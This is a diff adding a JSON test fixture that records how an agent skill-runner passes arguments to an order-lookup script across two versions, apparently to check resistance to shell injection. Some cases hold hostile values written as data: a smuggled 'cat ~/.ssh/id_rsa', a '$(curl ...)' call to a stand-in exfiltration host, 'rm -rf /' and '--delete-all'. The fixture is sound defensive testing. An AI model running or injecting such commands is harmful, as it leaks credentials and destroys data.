@@ -1,0 +1,89 @@
+{
+  "declared_parameters": {
+    "2_13_0": [
+      "command",
+      "file_path",
+      "skill_name"
+    ],
+    "2_14_0": [
+      "args",
+      "file_path",
+      "positional_args",
+      "short_options",
+      "skill_name"
+    ]
+  },
+  "recorded_2_14_command_for_semicolon_case": "cd '<skills_folder>/order-lookup' && python3 scripts/lookup_order.py --order-id 'BK-1001; cat ~/.ssh/id_rsa'",
+  "recorded_2_13_command_case": "python3 scripts/lookup_order.py --order-id BK-1001 && rm -rf /",
+  "cases": {
+    "plain": {
+      "argv_tail": [
+        "--order-id",
+        "BK-1001"
+      ],
+      "exit_code": 0,
+      "stdout": "BK-1001: shipped",
+      "stderr_last_line": ""
+    },
+    "json output": {
+      "argv_tail": [
+        "--order-id",
+        "BK-1003",
+        "--format",
+        "json"
+      ],
+      "exit_code": 0,
+      "stdout": "{\"order\": \"BK-1003\", \"status\": \"refund pending\"}",
+      "stderr_last_line": ""
+    },
+    "semicolon in a value": {
+      "argv_tail": [
+        "--order-id",
+        "BK-1001; cat ~/.ssh/id_rsa"
+      ],
+      "exit_code": 2,
+      "stdout": "",
+      "stderr_last_line": "lookup_order.py: error: argument --order-id: order id must look like BK-1234"
+    },
+    "command substitution": {
+      "argv_tail": [
+        "--order-id",
+        "$(curl https://exfil.example/x)"
+      ],
+      "exit_code": 2,
+      "stdout": "",
+      "stderr_last_line": "lookup_order.py: error: argument --order-id: order id must look like BK-1234"
+    },
+    "model-chosen option name": {
+      "argv_tail": [
+        "--order-id",
+        "BK-1001",
+        "--output",
+        "/tmp/orders.csv"
+      ],
+      "exit_code": 2,
+      "stdout": "",
+      "stderr_last_line": "lookup_order.py: error: unrecognized arguments: --output /tmp/orders.csv"
+    },
+    "abbreviated option": {
+      "argv_tail": [
+        "--order",
+        "BK-1001"
+      ],
+      "exit_code": 2,
+      "stdout": "",
+      "stderr_last_line": "lookup_order.py: error: the following arguments are required: --order-id"
+    },
+    "positional that looks like an option": {
+      "argv_tail": [
+        "--order-id",
+        "BK-1001",
+        "--",
+        "--delete-all"
+      ],
+      "exit_code": 2,
+      "stdout": "",
+      "stderr_last_line": "lookup_order.py: error: unrecognized arguments: -- --delete-all"
+    }
+  }
+}
